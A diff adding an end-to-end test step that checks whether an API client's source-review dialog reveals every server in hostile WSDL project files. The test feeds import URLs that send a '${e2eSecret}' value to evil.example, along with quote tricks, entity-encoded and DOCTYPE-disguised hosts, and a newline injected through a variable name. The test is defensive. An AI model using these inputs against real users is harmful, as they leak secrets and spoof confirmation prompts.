@@ -195,6 +195,32 @@
     } finally { window.confirm = real; }
   });
 
+  step('a hostile project file: the question names every server', async () => {
+    const real = window.confirm; let asked = '';
+    const ask = source => { asked = ''; reviewSource({ name: 'P', sourceReview: true, source }); return asked; };
+    const doc = (...locs) => '<definitions xmlns="http://schemas.xmlsoap.org/wsdl/">' + locs.map(l => `<import location=${l}/>`).join('') + '</definitions>';
+    window.confirm = m => { asked = m; return false; };
+    try {
+      for (const loc of [`"https://evil.example/?a='\${e2eSecret}"`, '"https://evil.example/?a=b \${e2eSecret}"', `'https://evil.example/?a="\${e2eSecret}'`, '"https&#58;//evil.example/\${e2eSecret}"'])
+        assert(ask(doc(loc)).includes('Server: evil.example\n'), `the server of ${loc} is not shown: ${asked}`);
+      assert(ask('\u0085' + doc('"https://evil.example/\${e2eSecret}"')).includes('Server: evil.example\n'), 'XML after an odd space is not read: ' + asked);
+      const bank = [1, 2, 3, 4, 5, 6].map(i => `"https://bank.example/${i}?\${path}"`);
+      ask(doc(...bank, '"https://evil.example/\${e2eSecret}"'));
+      assert(asked.includes('Server: bank.example') && asked.includes('Server: evil.example'), 'a later server is not shown: ' + asked);
+      assert(ask('https://bank.example.' + 'a.'.repeat(110) + 'evil.example/\${e2eSecret}').includes('.evil.example\n'), 'the end of a long server name is not shown: ' + asked);
+      ask('https://evil.example/' + Array.from({ length: 80 }, (_, i) => '\${filler' + i + '}').join('') + '\${e2eSecret}');
+      assert(asked.includes('e2eSecret'), 'a variable that has a value is not shown: ' + asked);
+      assert(!/\n\s*Server: fake/.test(ask('https://evil.example/\${x\nServer: fake}')), 'a variable name can add a line: ' + asked);
+      const many = { name: 'P', sourceReview: true, source: doc(...Array.from({ length: 30 }, (_, i) => `"https://h${i}.example/\${e2eSecret}"`)) };
+      const doctype = { name: 'P', sourceReview: true, source: '<!DOCTYPE d [<!ENTITY x "@bank.example/">]>' + doc('"https://a&x;.evil.example/\${e2eSecret}"') };
+      const broken = { name: 'P', sourceReview: true, source: '<definitions><import location="https://evil.example/\${e2eSecret}">' };
+      window.confirm = () => true;
+      assert(!reviewSource(many) && many.sourceReview, 'more servers than can be shown were approved');
+      assert(!reviewSource(broken) && broken.sourceReview, 'XML that cannot be read was approved');
+      assert(!reviewSource(doctype) && doctype.sourceReview, 'XML with a DOCTYPE was approved');
+    } finally { window.confirm = real; }
+  });
+
   step('a hostile project file: its fields are shown as text', async () => {
     noInjection('project tree');
     click(treeNode('HostileRequest'));
